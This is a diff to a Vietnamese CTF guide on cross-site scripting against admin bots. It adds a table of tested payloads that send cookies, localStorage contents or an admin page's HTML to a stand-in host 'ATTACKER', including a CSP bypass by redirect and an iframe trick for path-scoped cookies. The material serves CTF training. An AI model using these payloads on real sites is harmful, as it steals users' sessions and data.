@@ -6,7 +6,7 @@ Trong CTF, "người xem" gần như luôn là **một con bot đóng vai admin*
 
 ![Luồng tấn công XSS với bot admin](hinh-anh/luong-tan-cong-bot.svg)
 
-> **Môi trường đã chạy thử:** Chromium 156, với một máy chủ thử viết riêng gồm 156 ca kiểm thử (payload, bộ lọc giả lập, CSP, máy nhận dữ liệu ở origin khác). AngularJS 1.8.3, Vue 3.5 và Vue 2.7. Các dòng ghi "chưa thử" là kỹ thuật lấy từ tài liệu, chưa chạy lại được. Firefox và Safari có thể khác ở một vài payload hiếm.
+> **Môi trường đã chạy thử:** Chromium 156, với một máy chủ thử viết riêng gồm 156 ca kiểm thử (payload, bộ lọc giả lập, CSP, máy nhận dữ liệu ở origin khác). AngularJS 1.8.3, Vue 3.5 và Vue 2.7. Mục [Lấy flag](#lấy-flag) chạy thêm trên một lab giấu flag thật ở cookie, `localStorage` và trang admin. Các dòng ghi "chưa thử" là kỹ thuật lấy từ tài liệu, chưa chạy lại được. Firefox và Safari có thể khác ở một vài payload hiếm.
 
 ## Mục lục
 
@@ -172,14 +172,26 @@ AngularJS **trước 1.6** có "sandbox" chặn các cách trên. Mỗi bản c�
 
 ## Lấy flag
 
-| Tình huống | Hướng làm |
-|---|---|
-| Flag trong cookie không có `HttpOnly` | Gửi `document.cookie` về máy bạn |
-| Cookie có `HttpOnly` | Không đọc được cookie, nhưng mã của bạn chạy với cookie đó: dùng `fetch('/admin')` đọc trang rồi gửi nội dung về |
-| Flag chỉ hiện khi tài khoản của bạn được nâng quyền | Bắt bot gửi request nâng quyền thay bạn, kèm token CSRF đọc từ trang |
-| Flag trong `localStorage` | Gửi `JSON.stringify(localStorage)` về |
+`alert(1)` bật lên chỉ chứng minh JavaScript chạy được. Flag nằm trên trình duyệt của bot, và việc của bạn là chọn đúng payload cho đúng chỗ cất. Bảng dưới đã chạy thử trên Chromium, với một trình duyệt đóng vai bot có đủ năm chỗ cất flag: cookie thường, cookie phiên `HttpOnly` mở được trang `/admin`, cookie chỉ gửi cho đường dẫn `/admin`, `localStorage`, và một trang có CSP. Máy nhận dữ liệu nằm ở origin khác, giống thực tế.
 
-Payload mẫu cho từng trường hợp nằm trong [Lấy dữ liệu và hành động thay nạn nhân](Lay-Du-Lieu.md).
+| Flag nằm ở | Payload | Kết quả thử |
+|---|---|---|
+| Cookie thường | `<script>fetch('https://ATTACKER/?d='+encodeURIComponent(document.cookie))</script>` | Nhận được `flag=FLAG{...}`. Cookie `HttpOnly` không có mặt |
+| Cookie thường, không dùng được thẻ `<script>` | `<img src=x onerror="new Image().src='https://ATTACKER/?d='+btoa(document.cookie)">` | Nhận được cookie dạng base64 |
+| Trang chỉ admin xem được (cookie phiên `HttpOnly`) | `<script>fetch('/admin').then(r=>r.text()).then(t=>fetch('https://ATTACKER/',{method:'POST',body:t}))</script>` | Nhận được nguyên HTML trang admin, có flag |
+| Cookie gắn `Path=/admin` | `<script>var f=document.createElement('iframe');f.src='/admin';f.onload=()=>fetch('https://ATTACKER/?d='+encodeURIComponent(f.contentDocument.cookie));document.body.appendChild(f)</script>` | Nhận được cả cookie của `/admin`, giải thích ở [Cookie chỉ gửi cho một đường dẫn](Lay-Du-Lieu.md#cookie-chỉ-gửi-cho-một-đường-dẫn) |
+| `localStorage` | `<script>fetch('https://ATTACKER/?d='+encodeURIComponent(JSON.stringify(localStorage)))</script>` | Nhận được `{"token":"FLAG{...}"}` |
+| Trang có CSP `default-src 'self'` | `<script>location='https://ATTACKER/?d='+encodeURIComponent(document.cookie)</script>` | `fetch` ra ngoài bị CSP chặn, còn chuyển trang thì vẫn đi |
+| Bot không ra được Internet | `<script>fetch('/admin').then(r=>r.text()).then(t=>fetch('/api/binh-luan',{method:'POST',body:t}))</script>` | Nội dung trang admin hiện ra ở trang bình luận, giải thích ở [Bot không ra được Internet](Lay-Du-Lieu.md#bot-không-ra-được-internet) |
+| Flag chỉ hiện khi tài khoản của bạn được nâng quyền | Bắt bot gửi request nâng quyền thay bạn, kèm token CSRF đọc từ trang | Xem [Gửi request thay admin](Lay-Du-Lieu.md#gửi-request-thay-admin) |
+
+Ba điều rút ra khi thử:
+
+- **Đặt payload vào URL thì mã hoá nó trước**, vì `+`, `&`, `#`, dấu cách đều làm hỏng tham số. Cách nhanh: gõ `encodeURIComponent("<script>...</script>")` vào Console.
+- **Không biết flag ở cookie hay ở trang**, hãy gửi tất cả trong một lần bằng [payload blind XSS trọn gói](Lay-Du-Lieu.md#payload-blind-xss-trọn-gói).
+- **Máy nhận nên chạy `https://`** khi trang bị XSS chạy `https`. Trình duyệt chặn hoặc tự đổi sang `https` các request `http` đi ra từ một trang `https` (mixed content), và dữ liệu không tới được máy bạn.
+
+Payload mẫu cho mọi trường hợp, máy nhận dữ liệu và mẹo làm việc với bot nằm trong [Lấy dữ liệu và hành động thay nạn nhân](Lay-Du-Lieu.md).
 
 ## Công cụ
 
